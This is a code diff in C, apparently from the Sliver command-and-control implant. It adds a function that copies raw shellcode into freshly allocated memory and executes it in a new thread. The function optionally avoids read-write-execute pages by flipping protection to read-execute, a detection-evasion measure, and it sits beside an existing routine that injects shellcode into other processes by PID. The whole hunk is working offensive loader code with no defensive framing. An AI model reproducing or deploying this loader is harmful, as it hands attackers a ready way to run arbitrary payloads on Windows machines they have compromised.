@@ -15,6 +15,50 @@ static const char *g_inject_step = "";
 unsigned long sliver_inject_last_error(void) { return g_inject_error; }
 const char *sliver_inject_last_step(void) { return g_inject_step; }
 
+int sliver_local_shellcode(const unsigned char *data, size_t len, int rwx_pages) {
+  void *mem = NULL;
+  HANDLE thread = NULL;
+  DWORD old_protect = 0;
+  int rc = -1;
+
+  if (data == NULL || len == 0) {
+    return -1;
+  }
+  g_inject_step = "local";
+  g_inject_error = 0;
+  mem = VirtualAlloc(NULL, len, MEM_COMMIT | MEM_RESERVE,
+                     rwx_pages ? PAGE_EXECUTE_READWRITE : PAGE_READWRITE);
+  if (mem == NULL) {
+    g_inject_error = (unsigned long)GetLastError();
+    g_inject_step = "VirtualAlloc(local)";
+    LOG_DEBUG("inject: local VirtualAlloc(%u) failed (%lu)", (unsigned)len, g_inject_error);
+    return -1;
+  }
+  memcpy(mem, data, len);
+  if (!rwx_pages) {
+    /* Flip RW -> RX before the thread exists (the classic "no RWX" TaskReq). */
+    if (!VirtualProtect(mem, len, PAGE_EXECUTE_READ, &old_protect)) {
+      g_inject_error = (unsigned long)GetLastError();
+      g_inject_step = "VirtualProtect(local)";
+      LOG_DEBUG("inject: local VirtualProtect failed (%lu)", g_inject_error);
+      (void)VirtualFree(mem, 0, MEM_RELEASE);
+      return -1;
+    }
+  }
+  thread = CreateThread(NULL, 0, (LPTHREAD_START_ROUTINE)mem, NULL, 0, NULL);
+  if (thread == NULL) {
+    g_inject_error = (unsigned long)GetLastError();
+    g_inject_step = "CreateThread(local)";
+    LOG_DEBUG("inject: CreateThread(local) failed (%lu)", g_inject_error);
+    (void)VirtualFree(mem, 0, MEM_RELEASE);
+    return -1;
+  }
+  (void)CloseHandle(thread);
+  rc = 0;
+  LOG_DEBUG("inject: local shellcode thread started (%u bytes, rwx=%d)", (unsigned)len, rwx_pages);
+  return rc;
+}
+
 int sliver_inject_shellcode(uint32_t pid, const unsigned char *data, size_t len, int rwx_pages) {
   HANDLE process;
   void *remote = NULL;
